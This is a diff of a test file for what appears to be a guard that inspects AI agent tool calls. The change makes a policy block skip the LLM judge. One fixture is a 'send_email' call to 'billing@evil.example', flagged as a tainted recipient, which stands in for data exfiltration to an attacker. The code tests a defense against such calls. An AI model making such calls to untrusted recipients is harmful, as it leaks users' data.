@@ -49,7 +49,7 @@ describe("inspect", () => {
     expect(judgeFn).not.toHaveBeenCalled();
   });
 
-  it("keeps a policy block when the judge says benign", async () => {
+  it("returns a policy block without consulting the judge", async () => {
     const judgeFn = judgeReturning(benign);
     const call = makeCall("send_email", {
       to: "billing@evil.example",
@@ -60,10 +60,12 @@ describe("inspect", () => {
 
     const decision = await inspect(call, context, judgeFn);
 
-    expect(judgeFn).toHaveBeenCalledTimes(1);
+    // Block is already the top verdict: the judge can only escalate, so it is
+    // skipped entirely and the decision carries no judge result.
+    expect(judgeFn).not.toHaveBeenCalled();
     expect(decision.verdict).toBe("block");
     expect(decision.policyHits).toContain("recipient-tainted");
-    expect(decision.judge?.category).toBe("benign");
+    expect(decision.judge).toBeUndefined();
   });
 
   it("escalates an allow to block when the judge sees high risk", async () => {
